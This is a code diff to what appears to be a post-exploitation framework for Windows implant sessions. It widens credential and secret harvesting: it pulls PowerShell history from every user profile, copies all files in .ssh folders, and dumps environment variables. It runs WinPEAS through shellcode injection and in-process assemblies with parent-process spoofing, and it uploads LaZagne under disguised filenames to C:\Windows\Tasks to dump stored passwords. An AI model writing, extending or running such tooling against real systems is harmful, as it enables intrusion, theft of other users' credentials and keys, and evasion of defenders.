@@ -17,6 +17,7 @@ from .base import (
     parse_process_params, parse_execute_params, resolve_ppid,
     parse_shellcode_params, resolve_shellcode_pid,
     generate_peas_report,
+    fmt_assembly, fmt_execute, fmt_shellcode,
 )
 from .armory import get_script_path
 from ..core.database import get_db, execute_write
@@ -30,76 +31,76 @@ SKIP_FILENAMES = {"desktop.ini"}
 
 
 async def collect_ps_history(op_id: str, session_id: str, params: dict):
-    """Download PowerShell ConsoleHost_history.txt.
+    """Download PowerShell ConsoleHost_history.txt from all accessible user profiles.
 
-    Uses the session's Username property to build the default path.
-    If that fails, falls back to querying (Get-PSReadlineOption).HistorySavePath.
+    Enumerates C:\\Users to find all user directories, then attempts to download
+    the PS history file from each. This collects history from other users when
+    running with local admin privileges.
     """
     op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
-    # Extract the bare username from DOMAIN\user or user format
-    raw_username = session.username or ""
-    username = raw_username.split("\\")[-1] if "\\" in raw_username else raw_username
-
-    if not username:
-        op.log("Could not determine username from session, skipping PS history", level="warn")
-        return
-
-    default_path = (
-        f"C:\\Users\\{username}\\AppData\\Roaming\\Microsoft\\"
-        f"Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt"
-    )
-
-    # Attempt 1: download from default path
+    # Enumerate user directories under C:\Users
+    skip_dirs = {".", "..", "Public", "Default", "Default User", "All Users"}
+    user_dirs = []
     try:
-        op.log_cmd("download", default_path)
-        dl = await session.download(default_path)
-        raw = extract_download_data(dl)
-        if raw:
-            local = save_loot_file(op.op_id, op.session_id, "ConsoleHost_history.txt", raw)
-            op.store_loot(
-                "ps_history",
-                "ConsoleHost_history.txt",
-                file_path=local,
-                remote_path=default_path,
-                size_bytes=len(raw),
-            )
-            op.log(f"PS history collected ({len(raw)} bytes)")
-            return
-    except Exception:
-        op.log("Default PS history path failed, trying PSReadlineOption fallback...", level="warn")
-
-    # Attempt 2: query the actual path via PowerShell
-    try:
-        ps_cmd = "(Get-PSReadlineOption).HistorySavePath"
-        op.log_cmd("execute", "powershell.exe", ["-EP", "Bypass", "-Command", ps_cmd])
-        result = await session.execute(
-            "powershell.exe", ["-ExecutionPolicy", "Bypass", "-Command", ps_cmd], output=True
-        )
-        alt_path = result.Stdout.decode("utf-8", errors="replace").strip() if result.Stdout else ""
-
-        if not alt_path or not alt_path.endswith(".txt"):
-            op.log("PSReadlineOption returned no valid path", level="warn")
-            return
-
-        op.log_cmd("download", alt_path)
-        dl = await session.download(alt_path)
-        raw = extract_download_data(dl)
-        if raw:
-            local = save_loot_file(op.op_id, op.session_id, "ConsoleHost_history.txt", raw)
-            op.store_loot(
-                "ps_history",
-                "ConsoleHost_history.txt",
-                file_path=local,
-                remote_path=alt_path,
-                size_bytes=len(raw),
-            )
-            op.log(f"PS history collected from fallback path ({len(raw)} bytes)")
-        else:
-            op.log("PS history file empty or not found at fallback path", level="warn")
+        op.log_cmd("ls", "C:\\Users")
+        ls_result = await session.ls("C:\\Users")
+        if ls_result and ls_result.Files:
+            for entry in ls_result.Files:
+                if entry.IsDir and entry.Name not in skip_dirs:
+                    user_dirs.append(entry.Name)
     except Exception as e:
-        op.log(f"PS history collection failed: {e}", level="warn")
+        op.log(f"Could not enumerate C:\\Users: {e}", level="warn")
+
+    # Fallback: if ls failed, use the session username
+    if not user_dirs:
+        raw_username = session.username or ""
+        username = raw_username.split("\\")[-1] if "\\" in raw_username else raw_username
+        if username:
+            user_dirs = [username]
+        else:
+            op.log("Could not determine any user directories, skipping PS history", level="warn")
+            return
+
+    collected = 0
+    for user_dir in user_dirs:
+        history_path = (
+            f"C:\\Users\\{user_dir}\\AppData\\Roaming\\Microsoft\\"
+            f"Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt"
+        )
+        try:
+            op.log_cmd("download", history_path)
+            dl = await session.download(history_path)
+            raw = extract_download_data(dl)
+            if raw:
+                filename = f"ConsoleHost_history_{user_dir}.txt"
+                local = save_loot_file(op.op_id, op.session_id, filename, raw)
+                op.store_loot(
+                    "ps_history",
+                    filename,
+                    file_path=local,
+                    remote_path=history_path,
+                    size_bytes=len(raw),
+                )
+                collected += 1
+                op.log(f"PS history collected for {user_dir} ({len(raw)} bytes)")
+                text = raw.decode("utf-8", errors="replace")
+                lines = text.rstrip("\n").split("\n")
+                if len(lines) > 20:
+                    display = "\n".join(lines[-20:])
+                    display += f"\n\n[... showing last 20 of {len(lines)} lines — see Results for full output]"
+                else:
+                    display = text
+                op.log_output(display, header=f"download -- {history_path}")
+        except Exception:
+            # Access denied or file doesn't exist for this user — expected
+            continue
+
+    if collected == 0:
+        op.log("No PS history files found for any user", level="warn")
+    else:
+        op.log(f"PS history collection completed ({collected} user(s))")
 
 
 async def collect_env_vars(op_id: str, session_id: str, params: dict):
@@ -133,6 +134,10 @@ async def collect_env_vars(op_id: str, session_id: str, params: dict):
                     size_bytes=len(output),
                 )
                 op.log(f"Environment variables collected ({len(output)} bytes)")
+                display = output[:102400]
+                if len(output) > 102400:
+                    display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+                op.log_output(display, header="call_extension -- sa-env")
                 return
             op.log("sa-env BOF returned no output, falling back to GetEnv RPC", level="warn")
     except FileNotFoundError as e:
@@ -163,6 +168,10 @@ async def collect_env_vars(op_id: str, session_id: str, params: dict):
             size_bytes=len(output),
         )
         op.log(f"Environment variables collected ({len(output)} bytes)")
+        display = output[:102400]
+        if len(output) > 102400:
+            display += f"\n\n[... truncated, {len(output):,} bytes total — see Results for full output]"
+        op.log_output(display, header="get_env -- (all)")
     except Exception as e:
         op.log(f"get_env failed: {e}", level="error")
 
@@ -199,6 +208,9 @@ async def _recursive_collect(session, op, path: str, max_size: int, depth: int, 
     if not ls_result or not ls_result.Files:
         return
 
+    # Inside .ssh directories, collect all files regardless of extension
+    in_ssh_dir = path.rstrip("\\").rsplit("\\", 1)[-1].lower() == ".ssh"
+
     for entry in ls_result.Files:
         if entry.IsDir:
             if entry.Name in (".", "..", "AppData"):
@@ -209,7 +221,7 @@ async def _recursive_collect(session, op, path: str, max_size: int, depth: int, 
             if entry.Name in SKIP_FILENAMES:
                 continue
             ext = os.path.splitext(entry.Name)[1].lower()
-            if ext in COLLECT_EXTENSIONS and entry.Size <= max_size:
+            if (in_ssh_dir or ext in COLLECT_EXTENSIONS) and entry.Size <= max_size:
                 remote_full = f"{path}\\{entry.Name}"
                 try:
                     op.log_cmd("download", remote_full)
@@ -219,7 +231,7 @@ async def _recursive_collect(session, op, path: str, max_size: int, depth: int, 
                         local = save_loot_file(op.op_id, op.session_id, entry.Name, raw)
                         op.store_loot(
                             "file",
-                            entry.Name,
+                            remote_full,
                             file_path=local,
                             remote_path=remote_full,
                             size_bytes=len(raw),
@@ -248,6 +260,7 @@ async def collect_root_listing(op_id: str, session_id: str, params: dict):
                 description="C:\\ directory listing",
             )
             op.log("Root directory listing collected")
+            op.log_output(listing, header="ls -- C:\\")
     except Exception as e:
         op.log(f"Root listing failed: {e}", level="warn")
 
@@ -337,7 +350,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
         sc_cfg = parse_shellcode_params(params)
         shellcode_pid = await resolve_shellcode_pid(session, sc_cfg["shellcode_pid"])
         op.log(f"Shellcode config: target {sc_cfg['shellcode_pid'] or '(self)'} -> PID {shellcode_pid}")
-        op.log(f"[*] execute-shellcode -p {shellcode_pid} -- {winpeas_path.name}")
+        op.log(f"[*] {fmt_shellcode(winpeas_path.name, shellcode_pid)}")
         try:
             await session.execute_shellcode(data=agent_data, rwx=False, pid=shellcode_pid)
             op.log("WinPEAS launched via execute-shellcode (output not captured)")
@@ -354,7 +367,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
     proc_cfg = parse_process_params(params)
     ppid = await resolve_ppid(session, proc_cfg["ppid"])
     proc_args_str = " ".join(proc_cfg["process_args"])
-    op.log(f"Process config: {proc_cfg['process']} {proc_args_str} (PPID: {proc_cfg['ppid']} -> {ppid or 'none'})")
+    op.log_spoof(proc_cfg["process"], proc_args_str, proc_cfg["ppid"], ppid)
 
     # Parse requested checks; if empty, run everything.
     requested = [a for a in raw_arguments.split() if a.lower() != "quiet"]
@@ -398,6 +411,10 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
             size_bytes=len(combined),
         )
         op.log(f"WinPEAS Results collected ({len(combined)} bytes)")
+        display = combined[:102400]
+        if len(combined) > 102400:
+            display += f"\n\n[... truncated, {len(combined):,} bytes total — see Results for full output]"
+        op.log_output(display, header=fmt_assembly("WinPEAS", all_checks, in_process=True))
 
         # Generate HTML report via ParsingPeas
         db = get_db()
@@ -419,7 +436,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
     if fileanalysis:
         op.log("Starting file analysis pass (30min timeout)...")
         try:
-            op.log(f"[*] execute-assembly --in-process -- {winpeas_path.name} fileanalysis searchpf quiet")
+            op.log(f"[*] {fmt_assembly(winpeas_path.name, 'fileanalysis searchpf quiet', in_process=True)}")
             result = await execute_assembly_inprocess(
                 session, assembly=agent_data,
                 arguments="fileanalysis searchpf quiet",
@@ -461,13 +478,13 @@ async def _run_winpeas_pass(
     """
     try:
         if in_process:
-            op.log(f"[*] execute-assembly --in-process -- {binary_name} {arguments}")
+            op.log(f"[*] {fmt_assembly(binary_name, arguments, in_process=True)}")
             result = await execute_assembly_inprocess(
                 session, assembly=agent_data, arguments=arguments, timeout=timeout,
                 process=process, ppid=ppid, process_args=process_args,
             )
         else:
-            op.log(f"[*] execute-assembly -- {binary_name} {arguments}")
+            op.log(f"[*] {fmt_assembly(binary_name, arguments, ppid, process, process_args)}")
             result = await execute_assembly_sacrificial(
                 session, assembly=agent_data, arguments=arguments, timeout=timeout,
                 process=process, ppid=ppid, process_args=process_args,
@@ -544,17 +561,17 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
     # Resolve execute config (ppid only for execute method)
     exec_cfg = parse_execute_params(params)
     ppid = await resolve_ppid(session, exec_cfg["ppid"])
-    op.log(f"Execute config: PPID {exec_cfg['ppid']} -> {ppid or 'none'}")
 
     # Pick a random innocuous filename for the upload
     remote_name = random.choice(_DISGUISE_NAMES)
     remote_dir = "C:\\Windows\\Tasks"
     remote_path = f"{remote_dir}\\{remote_name}"
 
-    # Step 1: Upload
+    # Step 1: Upload (scale timeout for large files — assume ≥10 KB/s)
+    upload_timeout = max(300, len(binary_data) // 10000)
     op.log_cmd("upload", local_path.name, dest=remote_path)
     try:
-        await upload_overwrite(session, remote_path, binary_data)
+        await upload_overwrite(session, remote_path, binary_data, timeout=upload_timeout)
         op.log(f"Uploaded {local_path.name} as {remote_path}")
     except Exception as e:
         op.log(f"Upload failed: {e}", level="error")
@@ -562,7 +579,8 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
 
     # Step 2: Execute
     arg_list = arguments.split()
-    op.log(f"[*] execute -- {remote_path} {arguments}")
+    lazagne_header = fmt_execute(remote_path, arguments, ppid)
+    op.log(f"[*] {lazagne_header}")
     try:
         result = await execute_long(
             session, remote_path, arg_list,
@@ -571,6 +589,7 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
         stdout = result.Stdout.decode("utf-8", errors="replace") if result.Stdout else ""
         stderr = result.Stderr.decode("utf-8", errors="replace") if result.Stderr else ""
 
+        combined = ""
         if stdout.strip():
             local_file = save_loot_file(op.op_id, op.session_id, "lazagne_output.txt", stdout.encode())
             op.store_loot(
@@ -580,16 +599,16 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
                 description=f"LaZagne credential dump ({arguments})",
                 size_bytes=len(stdout),
             )
-            op.log(f"LaZagne output collected ({len(stdout)} bytes)")
-            display = stdout[:102400]
+            combined = stdout[:102400]
             if len(stdout) > 102400:
-                display += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
-            op.log(display, level="output")
+                combined += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
         else:
             op.log("LaZagne produced no stdout output", level="warn")
 
         if stderr.strip():
-            op.log(f"LaZagne stderr: {stderr.strip()}", level="warn")
+            combined += ("\n" if combined else "") + f"stderr: {stderr.strip()}"
+        if combined:
+            op.log_output(combined, header=lazagne_header)
 
     except Exception as e:
         op.log(f"LaZagne execution failed: {e}", level="error")
